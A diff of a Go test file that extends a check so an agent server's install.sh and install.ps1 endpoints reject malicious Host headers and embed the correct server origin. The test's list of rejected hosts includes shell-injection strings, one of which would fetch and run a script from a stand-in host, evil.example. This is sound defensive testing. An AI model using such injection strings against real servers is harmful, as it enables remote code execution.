@@ -91,26 +91,32 @@ func TestSignedInServerAnswersUnderItsOwnName(t *testing.T) {
 func TestInstallScriptRefusesAHostAShellWouldRun(t *testing.T) {
 	srv := httptest.NewServer((&AgentReleases{Dir: t.TempDir()}).Handler())
 	t.Cleanup(srv.Close)
-	for _, host := range []string{
-		"x$(wget$IFS'evil.example';sh$IFS'index.html')",
-		"x`id`", "x;id", `x"; id; "`, "x'y", "x$HOME", "x(y)", "-x", "x-",
-	} {
-		code, body := hosted(t, "GET", srv.URL+"/install.sh", host, nil, "")
-		if code == http.StatusOK || strings.Contains(body, "SERVER=") {
-			t.Errorf("Host %q: %d\n%s", host, code, body)
+	for _, path := range []string{"/install.sh", "/install.ps1"} {
+		for _, host := range []string{
+			"x$(wget$IFS'evil.example';sh$IFS'index.html')",
+			"x`id`", "x;id", `x"; id; "`, "x'y", "x$HOME", "x(y)", "-x", "x-",
+		} {
+			code, body := hosted(t, "GET", srv.URL+path, host, nil, "")
+			if code == http.StatusOK || strings.Contains(body, "SERVER=") || strings.Contains(body, "$Server") {
+				t.Errorf("%s Host %q: %d\n%s", path, host, code, body)
+			}
 		}
 	}
-	for host, want := range map[string]string{
-		"outpost.example":      `SERVER="https://outpost.example"`,
-		"outpost.example:8443": `SERVER="https://outpost.example:8443"`,
-		"127.0.0.1:8080":       `SERVER="http://127.0.0.1:8080"`,
-		"localhost:8080":       `SERVER="http://localhost:8080"`,
-		"[::1]:8080":           `SERVER="http://[::1]:8080"`,
-		"10.0.0.5":             `SERVER="https://10.0.0.5"`,
+	for host, origin := range map[string]string{
+		"outpost.example":      "https://outpost.example",
+		"outpost.example:8443": "https://outpost.example:8443",
+		"127.0.0.1:8080":       "http://127.0.0.1:8080",
+		"localhost:8080":       "http://localhost:8080",
+		"[::1]:8080":           "http://[::1]:8080",
+		"10.0.0.5":             "https://10.0.0.5",
 	} {
 		code, body := hosted(t, "GET", srv.URL+"/install.sh", host, nil, "")
-		if code != http.StatusOK || !strings.Contains(body, want+"\n") {
-			t.Errorf("Host %q: %d, want %s in\n%.200s", host, code, want, body)
+		if code != http.StatusOK || !strings.Contains(body, `SERVER="`+origin+`"`+"\n") {
+			t.Errorf("install.sh Host %q: %d, want %s in\n%.200s", host, code, origin, body)
+		}
+		code, body = hosted(t, "GET", srv.URL+"/install.ps1", host, nil, "")
+		if code != http.StatusOK || !strings.Contains(body, "$Server = '"+origin+"'\n") {
+			t.Errorf("install.ps1 Host %q: %d, want %s in\n%.200s", host, code, origin, body)
 		}
 	}
 }
@@ -458,7 +464,7 @@ func TestWakesGoToAMachineOnceItHasProved(t *testing.T) {
 // ticketAs buys a socket ticket with token, as a client that says it is of clientType.
 func (h *harness) ticketAs(token, clientType string) string {
 	h.t.Helper()
-	req, _ := http.NewRequest("POST", h.srv.URL+"/api/v2/ws-ticket", nil)
+	req, _ := http.NewRequest("POST", h.srv.URL+sc.TicketPath, nil)
 	req.Header.Set("Authorization", "Bearer "+token)
 	if clientType != "" {
 		req.Header.Set("X-Outpost-Client", clientType)
